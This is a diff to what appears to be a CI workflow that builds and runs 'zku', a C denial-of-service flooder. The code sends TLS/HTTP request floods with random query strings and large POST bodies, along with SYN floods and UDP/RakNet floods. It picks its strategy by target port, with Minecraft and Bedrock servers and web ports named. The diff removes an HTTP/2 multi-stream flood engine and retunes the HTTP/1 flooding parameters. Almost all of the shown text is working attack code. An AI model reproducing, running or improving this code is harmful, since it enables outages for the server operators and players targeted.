@@ -35,10 +35,6 @@ jobs:
             sudo apt-get install -y -qq libssl-dev >/dev/null 2>&1
           fi
 
-          if ! printf '#include <nghttp2/nghttp2.h>\n' | gcc -E - >/dev/null 2>&1; then
-            sudo apt-get install -y -qq libnghttp2-dev >/dev/null 2>&1
-          fi
-
           cat > zku.c <<'zkuEOF'
           #define _GNU_SOURCE
           #include <stdio.h>
@@ -64,29 +60,24 @@ jobs:
           #include <openssl/ssl.h>
           #include <openssl/err.h>
           #endif
-          #ifdef HAVE_NGHTTP2
-          #include <nghttp2/nghttp2.h>
-          #endif
 
           #define UDP_BATCH 64
           #define RBUF_SZ   16384
           #define REQ_MAX   16384
           #define PAY_MAX   1442
           #define SYN_OPTLEN 20
-          #define BSLOT     256
+          #define BSLOT     384
           #define PAD_LEN   1024
           #define PIPE_GET  32
           #define PIPE_POST 8
-          #define POST_BODY 262144
-          #define FLOW_LIFE   60000
-          #define H2_STREAMS  128
-          #define H2_SLOT     64
+          #define POST_BODY 32768
+          #define FLOW_BUDGET 4194304
+          #define FLOW_LIFE   20000
 
           enum { ST_CONN = 0, ST_TLS = 1, ST_WR = 2, ST_RD = 3 };
           enum { PL_RAW = 0, PL_RAKNET = 1 };
           enum { BP_STATUS = 1, BP_LOGIN = 2, BP_LEGACY = 3, BP_RAKNET = 4, BP_HTTP = 5,
-                 BP_QUERY = 6, BP_POST = 7, BP_TLS = 8, BP_TLS_POST = 9,
-                 BP_H2 = 10, BP_H2_POST = 11 };
+                 BP_QUERY = 6, BP_POST = 7, BP_TLS = 8, BP_TLS_POST = 9 };
 
           typedef unsigned long long ull;
           static volatile sig_atomic_t g_run = 1;
@@ -399,7 +390,7 @@ jobs:
           }
 
           /* ════════════════════════════════════════════════════════════════
-             BYPASS ENGINE v2 — session resumption + h2 + 256KB POST + line-rate
+             BYPASS ENGINE — session resumption + aggressive pipelining
              ════════════════════════════════════════════════════════════════ */
 
           typedef struct {
@@ -422,19 +413,11 @@ jobs:
 
           static int pick_strat(int i, int port)
           {
-          #ifdef HAVE_NGHTTP2
-              static const int web443[] = {10,11,10,11,10,11};
-          #else
-              static const int web443[] = {8,9,8,9,8,9};
-          #endif
               static const int be[]     = {4,4,4,4,4,4};
               static const int mc[]     = {1,2,1,3,6,2};
+              static const int web443[] = {8,9,8,9,8,9};
               static const int web80[]  = {5,7,5,7,5,7};
-          #ifdef HAVE_NGHTTP2
-              static const int any[]    = {10,11,8,5,9,7};
-          #else
               static const int any[]    = {8,5,9,7,4,1};
-          #endif
               if (port == 19132 || port == 19133) return be[i % 6];
               if (port == 25565) return mc[i % 6];
               if (port == 443 || port == 8443) return web443[i % 6];
@@ -442,21 +425,11 @@ jobs:
               return any[i % 6];
           }
 
-          static int pick_strat_h1(int i, int port)
-          {
-              int s = pick_strat(i, port);
-          #ifdef HAVE_NGHTTP2
-              if (s == BP_H2) return BP_TLS;
-              if (s == BP_H2_POST) return BP_TLS_POST;
-          #endif
-              return s;
-          }
-
           static int flow_open(struct sockaddr_in *dst, int big)
           {
               int fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK, 0);
               if (fd < 0) return -1;
-              int one = 1, rb = 65536, sb = big ? (1 << 20) : (128 << 10);
+              int one = 1, rb = 65536, sb = big ? (512 << 10) : (128 << 10);
               setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &one, sizeof one);
           #ifdef TCP_QUICKACK
               setsockopt(fd, IPPROTO_TCP, TCP_QUICKACK, &one, sizeof one);
@@ -580,7 +553,7 @@ jobs:
           {
               barg_t *a = (barg_t*)p;
               int one_shot = (a->strat == BP_STATUS || a->strat == BP_LOGIN || a->strat == BP_LEGACY);
-              size_t pcap = 4194304;
+              size_t pcap = 524288;
 
               unsigned char *pbuf = (unsigned char*)malloc(pcap);
               bslot_t *sl = (bslot_t*)calloc(BSLOT, sizeof(bslot_t));
@@ -702,6 +675,7 @@ jobs:
                           atomic_fetch_add_explicit(&g_bytes, (ull)w, memory_order_relaxed);
                           atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
                           if (one_shot) break;
+                          if (s->sent >= FLOW_BUDGET) { dead = 1; break; }
                       }
                       if (dead) { slot_close(s, ep); continue; }
 
@@ -716,7 +690,7 @@ jobs:
                   }
 
                   int opened = 0;
-                  for (int i = 0; i < BSLOT && opened < 96; i++) {
+                  for (int i = 0; i < BSLOT && opened < 128; i++) {
                       bslot_t *s = &sl[i];
                       if (s->fd >= 0 && now >= s->deadline) slot_close(s, ep);
                       if (s->state == 0) { slot_open(s, a, ep, &st); opened++; }
@@ -730,416 +704,6 @@ jobs:
               close(ep); free(pbuf); free(sl);
               return NULL;
           }
-
-          /* ── HTTP/2 bypass engine ── */
-
-          #ifdef HAVE_NGHTTP2
-
-          typedef struct {
-              unsigned char *data;
-              size_t len;
-              size_t pos;
-          } h2body_t;
-
-          typedef struct {
-              int fd;
-              int state;
-              long long born, deadline;
-              SSL *ssl;
-              nghttp2_session *h2s;
-              int active_streams;
-              h2body_t bodies[H2_STREAMS];
-              int body_idx;
-              int off, sent;
-          } h2slot_t;
-
-          typedef struct {
-              struct sockaddr_in dst;
-              const char *host;
-              int port;
-              int use_post;
-              unsigned char *body;
-              size_t body_len;
-              int h1_plen;
-              unsigned char *h1_buf;
-              SSL_SESSION *session;
-          } h2arg_t;
-
-          static ssize_t h2_send_cb(nghttp2_session *session, const uint8_t *data,
-                                     size_t len, int flags, void *user_data)
-          {
-              h2slot_t *s = (h2slot_t*)user_data;
-              ssize_t w;
-          #ifndef NO_TLS
-              if (s->ssl) w = SSL_write(s->ssl, data, len);
-              else
-          #endif
-              w = write(s->fd, data, len);
-              if (w < 0) {
-                  if (errno == EAGAIN || errno == EWOULDBLOCK) return NGHTTP2_ERR_WOULDBLOCK;
-                  return NGHTTP2_ERR_CALLBACK_FAILURE;
-              }
-              return w;
-          }
-
-          static ssize_t h2_recv_cb(nghttp2_session *session, uint8_t *buf,
-                                     size_t len, int flags, void *user_data)
-          {
-              h2slot_t *s = (h2slot_t*)user_data;
-              ssize_t r;
-          #ifndef NO_TLS
-              if (s->ssl) r = SSL_read(s->ssl, buf, len);
-              else
-          #endif
-              r = read(s->fd, buf, len);
-              if (r < 0) {
-                  if (errno == EAGAIN || errno == EWOULDBLOCK) return NGHTTP2_ERR_WOULDBLOCK;
-                  return NGHTTP2_ERR_CALLBACK_FAILURE;
-              }
-              if (r == 0) return NGHTTP2_ERR_EOF;
-              return r;
-          }
-
-          static int h2_on_stream_close_cb(nghttp2_session *session, int32_t stream_id,
-                                            uint32_t err, void *user_data)
-          {
-              h2slot_t *s = (h2slot_t*)user_data;
-              if (s->active_streams > 0) s->active_streams--;
-              return 0;
-          }
-
-          static int h2_on_data_chunk_cb(nghttp2_session *session, uint8_t flags,
-                                          int32_t stream_id, const uint8_t *data,
-                                          size_t len, void *user_data)
-          {
-              return 0;
-          }
-
-          static int h2_on_frame_recv_cb(nghttp2_session *session,
-                                         const nghttp2_frame *frame, void *user_data)
-          {
-              return 0;
-          }
-
-          static ssize_t h2_data_read_cb(nghttp2_session *session, int32_t stream_id,
-                                          uint8_t *buf, size_t len, uint32_t *data_flags,
-                                          nghttp2_data_source *source, void *user_data)
-          {
-              h2body_t *b = (h2body_t*)source->ptr;
-              if (!b || !b->data) return 0;
-              size_t rem = b->len - b->pos;
-              size_t cp = rem < len ? rem : len;
-              if (cp == 0) { *data_flags |= NGHTTP2_DATA_FLAG_EOF; return 0; }
-              memcpy(buf, b->data + b->pos, cp);
-              b->pos += cp;
-              if (b->pos >= b->len) *data_flags |= NGHTTP2_DATA_FLAG_EOF;
-              return (ssize_t)cp;
-          }
-
-          static int h2_submit_req(h2slot_t *s, h2arg_t *a, unsigned *st)
-          {
-              if (!s->h2s) return -1;
-              char path[32];
-              snprintf(path, sizeof path, "/?%08x", rnd32(st));
-
-              nghttp2_nv hdrs[5];
-              int nh = 0;
-              hdrs[nh].name = (uint8_t*)":method";
-              hdrs[nh].value = (uint8_t*)(a->use_post ? "POST" : "GET");
-              hdrs[nh].namelen = 7;
-              hdrs[nh].valuelen = a->use_post ? 4 : 3;
-              hdrs[nh].flags = NGHTTP2_NV_FLAG_NONE;
-              nh++;
-              hdrs[nh].name = (uint8_t*)":path";
-              hdrs[nh].value = (uint8_t*)path;
-              hdrs[nh].namelen = 5;
-              hdrs[nh].valuelen = strlen(path);
-              hdrs[nh].flags = NGHTTP2_NV_FLAG_NONE;
-              nh++;
-              hdrs[nh].name = (uint8_t*)":scheme";
-              hdrs[nh].value = (uint8_t*)"https";
-              hdrs[nh].namelen = 7;
-              hdrs[nh].valuelen = 5;
-              hdrs[nh].flags = NGHTTP2_NV_FLAG_NONE;
-              nh++;
-              hdrs[nh].name = (uint8_t*)":authority";
-              hdrs[nh].value = (uint8_t*)a->host;
-              hdrs[nh].namelen = 10;
-              hdrs[nh].valuelen = strlen(a->host);
-              hdrs[nh].flags = NGHTTP2_NV_FLAG_NONE;
-              nh++;
-
-              nghttp2_data_provider *dp = NULL;
-              nghttp2_data_provider dpst;
-              if (a->use_post && a->body && a->body_len > 0) {
-                  h2body_t *b = &s->bodies[s->body_idx % H2_STREAMS];
-                  s->body_idx++;
-                  b->data = a->body;
-                  b->len = a->body_len;
-                  b->pos = 0;
-                  dpst.source.ptr = b;
-                  dpst.read_callback = h2_data_read_cb;
-                  dp = &dpst;
-                  hdrs[nh].name = (uint8_t*)"content-type";
-                  hdrs[nh].value = (uint8_t*)"application/octet-stream";
-                  hdrs[nh].namelen = 12;
-                  hdrs[nh].valuelen = 24;
-                  hdrs[nh].flags = NGHTTP2_NV_FLAG_NONE;
-                  nh++;
-              }
-
-              int32_t sid = nghttp2_submit_request(s->h2s, NULL, hdrs, nh, dp, s);
-              if (sid > 0) s->active_streams++;
-              return sid;
-          }
-
-          static void h2_slot_close(h2slot_t *s, int ep)
-          {
-              if (s->h2s) { nghttp2_session_del(s->h2s); s->h2s = NULL; }
-          #ifndef NO_TLS
-              if (s->ssl) { SSL_free(s->ssl); s->ssl = NULL; }
-          #endif
-              if (s->fd >= 0) {
-                  epoll_ctl(ep, EPOLL_CTL_DEL, s->fd, NULL);
-                  close(s->fd);
-              }
-              s->fd = -1;
-              s->state = 0;
-              s->active_streams = 0;
-          }
-
-          static void h2_slot_open(h2slot_t *s, h2arg_t *a, int ep)
-          {
-              s->fd = flow_open(&a->dst, 1);
-              if (s->fd < 0) { s->state = 0; return; }
-              s->state = 1;
-              s->born = ms_now();
-              s->deadline = s->born + FLOW_LIFE;
-              s->active_streams = 0;
-              s->off = 0;
-              s->sent = 0;
-              s->body_idx = 0;
-              s->h2s = NULL;
-          #ifndef NO_TLS
-              s->ssl = SSL_new(g_ctx);
-              if (s->ssl) {
-                  SSL_set_fd(s->ssl, s->fd);
-                  SSL_set_tlsext_host_name(s->ssl, a->host);
-                  if (a->session) SSL_set_session(s->ssl, a->session);
-                  s->state = 2;
-              } else {
-                  close(s->fd); s->fd = -1; s->state = 0;
-                  return;
-              }
-          #endif
-              struct epoll_event e = { .events = EPOLLOUT, .data.ptr = s };
-              if (epoll_ctl(ep, EPOLL_CTL_ADD, s->fd, &e) != 0) h2_slot_close(s, ep);
-          }
-
-          static void *h2_bypass_thread(void *p)
-          {
-              h2arg_t *a = (h2arg_t*)p;
-
-              a->body = NULL;
-              a->body_len = 0;
-              a->h1_buf = NULL;
-              a->h1_plen = 0;
-              a->session = NULL;
-
-              if (a->use_post) {
-                  a->body = (unsigned char*)malloc(POST_BODY);
-                  if (!a->body) return NULL;
-                  unsigned bs = 12345;
-                  for (int i = 0; i < POST_BODY; i += 8) {
-                      unsigned v = rnd32(&bs);
-                      memcpy(a->body + i, &v, 4);
-                      v = rnd32(&bs);
-                      memcpy(a->body + i + 4, &v, 4);
-                  }
-                  a->body_len = POST_BODY;
-              }
-
-              a->h1_buf = (unsigned char*)malloc(65536);
-              if (!a->h1_buf) { if (a->body) free(a->body); a->body = NULL; return NULL; }
-              {
-                  unsigned bs = 99999;
-                  int w = snprintf((char*)a->h1_buf, 65536,
-                      "%s /?%08x HTTP/1.1\r\nHost: %s\r\n"
-                      "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36\r\n"
-                      "Accept: */*\r\nConnection: keep-alive\r\n\r\n",
-                      a->use_post ? "POST" : "GET", rnd32(&bs), a->host);
-                  a->h1_plen = w;
-              }
-
-              h2slot_t *sl = (h2slot_t*)calloc(H2_SLOT, sizeof(h2slot_t));
-              if (!sl) { if (a->body) free(a->body); free(a->h1_buf); a->body = NULL; a->h1_buf = NULL; return NULL; }
-
-              int ep = epoll_create1(0);
-              if (ep < 0) { free(sl); if (a->body) free(a->body); free(a->h1_buf); a->body = NULL; a->h1_buf = NULL; return NULL; }
-
-              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
-
-              for (int i = 0; i < H2_SLOT; i++) { sl[i].fd = -1; h2_slot_open(&sl[i], a, ep); }
-
-              struct epoll_event evs[128];
-              unsigned char junk[16384];
-              nghttp2_session_callbacks *cbs = NULL;
-              int cbs_inited = 0;
-
-              while (g_run) {
-                  int n = epoll_wait(ep, evs, 128, 5);
-                  long long now = ms_now();
-
-                  for (int i = 0; i < n; i++) {
-                      h2slot_t *s = (h2slot_t*)evs[i].data.ptr;
-                      uint32_t e = evs[i].events;
-                      if (s->fd < 0) { s->state = 0; continue; }
-
-                      if (s->state == 1) {
-                          int err = 0; socklen_t el = sizeof err;
-                          if (e & (EPOLLERR | EPOLLHUP)) { h2_slot_close(s, ep); continue; }
-                          if (!(e & EPOLLOUT)) continue;
-                          if (getsockopt(s->fd, SOL_SOCKET, SO_ERROR, &err, &el) != 0 || err) {
-                              h2_slot_close(s, ep); continue;
-                          }
-                          s->state = 2;
-                          struct epoll_event m = { .events = EPOLLOUT | EPOLLIN, .data.ptr = s };
-                          epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &m);
-                          continue;
-                      }
-
-                      if (s->state == 2) {
-                          if (!s->ssl) { h2_slot_close(s, ep); continue; }
-                          int r = SSL_connect(s->ssl);
-                          if (r == 1) {
-                              SSL_SESSION *ns = SSL_get1_session(s->ssl);
-                              if (ns) {
-                                  if (a->session) SSL_SESSION_free(a->session);
-                                  a->session = ns;
-                              }
-                              const unsigned char *alpn = NULL;
-                              unsigned int alen = 0;
-          #ifndef NO_TLS
-                              SSL_get0_alpn_selected(s->ssl, &alpn, &alen);
-          #endif
-                              if (alpn && alen == 2 && alpn[0] == 'h' && alpn[1] == '2') {
-                                  if (!cbs_inited) {
-                                      if (nghttp2_session_callbacks_new(&cbs) == 0) {
-                                          nghttp2_session_callbacks_set_send_callback(cbs, h2_send_cb);
-                                          nghttp2_session_callbacks_set_recv_callback(cbs, h2_recv_cb);
-                                          nghttp2_session_callbacks_set_on_stream_close_callback(cbs, h2_on_stream_close_cb);
-                                          nghttp2_session_callbacks_set_on_data_chunk_recv_callback(cbs, h2_on_data_chunk_cb);
-                                          nghttp2_session_callbacks_set_on_frame_recv_callback(cbs, h2_on_frame_recv_cb);
-                                          cbs_inited = 1;
-                                      }
-                                  }
-                                  if (cbs_inited && nghttp2_session_client_new(&s->h2s, cbs, s) == 0) {
-                                      nghttp2_settings_entry iv[] = {
-                                          { NGHTTP2_SETTINGS_MAX_CONCURRENT_STREAMS, H2_STREAMS },
-                                          { NGHTTP2_SETTINGS_INITIAL_WINDOW_SIZE, 1 << 20 },
-                                      };
-                                      nghttp2_submit_settings(s->h2s, NGHTTP2_FLAG_NONE, iv, 2);
-                                      nghttp2_submit_window_update(s->h2s, NGHTTP2_FLAG_NONE, 0, (int32_t)(1 << 20) - 65535);
-                                      s->state = 3;
-                                      s->active_streams = 0;
-                                      for (int k = 0; k < H2_STREAMS; k++) {
-                                          if (h2_submit_req(s, a, &st) < 0) break;
-                                      }
-                                      nghttp2_session_send(s->h2s);
-                                  } else {
-                                      s->state = 4;
-                                  }
-                              } else {
-                                  s->state = 4;
-                              }
-                          } else {
-                              int se = SSL_get_error(s->ssl, r);
-                              if (se == SSL_ERROR_WANT_READ) {
-                                  struct epoll_event m = { .events = EPOLLIN, .data.ptr = s };
-                                  epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &m);
-                              } else if (se == SSL_ERROR_WANT_WRITE) {
-                                  struct epoll_event m = { .events = EPOLLOUT, .data.ptr = s };
-                                  epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &m);
-                              } else {
-                                  h2_slot_close(s, ep);
-                              }
-                              continue;
-                          }
-                      }
-
-                      if (s->state == 3 && s->h2s) {
-                          if (e & (EPOLLERR | EPOLLHUP)) { h2_slot_close(s, ep); continue; }
-                          if (e & EPOLLIN) {
-                              int rv = nghttp2_session_recv(s->h2s);
-                              if (rv != 0) { h2_slot_close(s, ep); continue; }
-                          }
-                          if (e & EPOLLOUT) {
-                              int rv = nghttp2_session_send(s->h2s);
-                              if (rv != 0) { h2_slot_close(s, ep); continue; }
-                          }
-                          while (s->active_streams < H2_STREAMS && g_run) {
-                              if (h2_submit_req(s, a, &st) < 0) break;
-                          }
-                          nghttp2_session_send(s->h2s);
-                          struct epoll_event m = { .events = EPOLLIN | EPOLLOUT, .data.ptr = s };
-                          epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &m);
-                          continue;
-                      }
-
-                      if (s->state == 4) {
-                          if (e & (EPOLLERR | EPOLLHUP)) { h2_slot_close(s, ep); continue; }
-                          if (e & EPOLLIN) {
-                              for (;;) {
-                                  ssize_t r;
-          #ifndef NO_TLS
-                                  if (s->ssl) r = SSL_read(s->ssl, junk, sizeof junk);
-                                  else
-          #endif
-                                  r = read(s->fd, junk, sizeof junk);
-                                  if (r <= 0) break;
-                              }
-                          }
-                          if (e & EPOLLOUT && a->h1_buf && a->h1_plen > 0) {
-                              while (s->off < a->h1_plen) {
-                                  ssize_t w;
-          #ifndef NO_TLS
-                                  if (s->ssl) w = SSL_write(s->ssl, a->h1_buf + s->off, a->h1_plen - s->off);
-                                  else
-          #endif
-                                  w = write(s->fd, a->h1_buf + s->off, (size_t)(a->h1_plen - s->off));
-                                  if (w > 0) {
-                                      s->off += (int)w;
-                                      s->sent += (int)w;
-                                      atomic_fetch_add_explicit(&g_bytes, (ull)w, memory_order_relaxed);
-                                      atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
-                                  } else break;
-                              }
-                              if (s->off >= a->h1_plen) s->off = 0;
-                          }
-                          struct epoll_event m = { .events = EPOLLIN | EPOLLOUT, .data.ptr = s };
-                          epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &m);
-                          continue;
-                      }
-                  }
-
-                  for (int i = 0; i < H2_SLOT; i++) {
-                      h2slot_t *s = &sl[i];
-                      if (s->fd >= 0 && now >= s->deadline) h2_slot_close(s, ep);
-                      if (s->state == 0) h2_slot_open(s, a, ep);
-                  }
-              }
-
-              for (int i = 0; i < H2_SLOT; i++) if (sl[i].fd >= 0) h2_slot_close(&sl[i], ep);
-              if (cbs_inited && cbs) nghttp2_session_callbacks_del(cbs);
-              if (a->session) { SSL_SESSION_free(a->session); a->session = NULL; }
-              if (a->body) { free(a->body); a->body = NULL; }
-              if (a->h1_buf) { free(a->h1_buf); a->h1_buf = NULL; }
-              close(ep);
-              free(sl);
-              return NULL;
-          }
-
-          #endif /* HAVE_NGHTTP2 */
 
           /* ── bypass udp ── */
 
@@ -1475,18 +1039,10 @@ jobs:
                       SSL_SESS_CACHE_CLIENT | SSL_SESS_CACHE_NO_INTERNAL_STORE);
                   SSL_CTX_set_mode(g_ctx, SSL_MODE_RELEASE_BUFFERS);
                   SSL_CTX_set_options(g_ctx, SSL_OP_LEGACY_SERVER_CONNECT);
-          #ifdef HAVE_NGHTTP2
-                  static const unsigned char alpn_list[] = {
-                      2, 'h', '2',
-                      8, 'h','t','t','p','/','1','.','1'
-                  };
-                  SSL_CTX_set_alpn_protos(g_ctx, alpn_list, sizeof(alpn_list));
-          #else
                   static const unsigned char alpn_list[] = {
                       8, 'h','t','t','p','/','1','.','1'
                   };
                   SSL_CTX_set_alpn_protos(g_ctx, alpn_list, sizeof(alpn_list));
-          #endif
               }
           #endif
 
@@ -1510,50 +1066,9 @@ jobs:
                   targ_t ta = { .dst = dst };
                   pthread_t th[256];
                   int k = 0;
-                  barg_t *args = NULL;
-                  int n_args = 0;
-
-          #ifdef HAVE_NGHTTP2
-                  int nh2 = nt / 2;
-                  if (nh2 < 4) nh2 = 4;
-                  if (nh2 > 60) nh2 = 60;
-                  h2arg_t *h2args = (h2arg_t*)calloc((size_t)nh2, sizeof(h2arg_t));
-                  if (h2args) {
-                      for (int i = 0; i < nh2 && k < 250; i++) {
-                          h2args[i].dst = dst;
-                          h2args[i].host = host;
-                          h2args[i].port = port;
-                          h2args[i].use_post = (i % 2 == 1);
-                          h2args[i].body = NULL;
-                          h2args[i].body_len = 0;
-                          h2args[i].h1_buf = NULL;
-                          h2args[i].h1_plen = 0;
-                          h2args[i].session = NULL;
-                          pthread_create(&th[k++], NULL, h2_bypass_thread, &h2args[i]);
-                      }
-                  }
-                  n_args = nt - nh2;
-                  if (n_args < 8) n_args = 8;
-                  args = (barg_t*)calloc((size_t)n_args, sizeof(barg_t));
+                  barg_t *args = (barg_t*)calloc((size_t)nt, sizeof(barg_t));
                   if (args) {
-                      for (int i = 0; i < n_args && k < 250; i++) {
-                          args[i].dst = dst;
-                          args[i].host = host;
-                          args[i].port = port;
-                          args[i].strat = pick_strat_h1(i, port);
-                          if (args[i].strat == BP_RAKNET || args[i].strat == BP_QUERY)
-                              pthread_create(&th[k++], NULL, bypass_udp_thread, &args[i]);
-                          else
-                              pthread_create(&th[k++], NULL, bypass_loop, &args[i]);
-                      }
-                  }
-                  printf("[zku] bypass %s:%d h2=on h2thr=%d h1thr=%d dur=%ld\n",
-                         host, port, nh2, n_args, dur);
-          #else
-                  n_args = nt;
-                  args = (barg_t*)calloc((size_t)n_args, sizeof(barg_t));
-                  if (args) {
-                      for (int i = 0; i < n_args && k < 250; i++) {
+                      for (int i = 0; i < nt && k < 250; i++) {
                           args[i].dst = dst;
                           args[i].host = host;
                           args[i].port = port;
@@ -1564,18 +1079,14 @@ jobs:
                               pthread_create(&th[k++], NULL, bypass_loop, &args[i]);
                       }
                   }
-                  printf("[zku] bypass %s:%d h2=off thr=%d dur=%ld\n", host, port, n_args, dur);
-          #endif
-
                   int ns = nt / 4;
                   if (ns < 2) ns = 2;
                   for (int i = 0; i < ns && k < 256; i++) pthread_create(&th[k++], NULL, syn_thread, &ta);
+                  printf("[zku] bypass %s:%d flows=%d thr=%d dur=%ld\n",
+                         host, port, BSLOT * nt, k, dur);
                   for (long s = 0; s < dur && g_run; s++) sleep(1);
                   g_run = 0;
                   for (int i = 0; i < k; i++) pthread_join(th[i], NULL);
-          #ifdef HAVE_NGHTTP2
-                  if (h2args) free(h2args);
-          #endif
                   if (args) free(args);
               }
               else if (!strcmp(mode, "mcbe") || !strcmp(mode, "voice")) {
@@ -1661,11 +1172,8 @@ jobs:
           }
           zkuEOF
 
-          if gcc -O3 -march=native -pthread -DHAVE_NGHTTP2 -o zku zku.c -lssl -lcrypto -lnghttp2 2>/dev/null; then
-            echo "built with h2+tls"
-          elif gcc -O3 -march=native -pthread -o zku zku.c -lssl -lcrypto 2>/dev/null; then
-            echo "built with tls"
-          else
+          if ! gcc -O3 -march=native -pthread -o zku zku.c -lssl -lcrypto 2>/dev/null; then
+            if [ "$MODE" = "https" ]; then echo "FATAL: no tls" >&2; exit 1; fi
             gcc -O3 -march=native -DNO_TLS -pthread -o zku zku.c
           fi
 
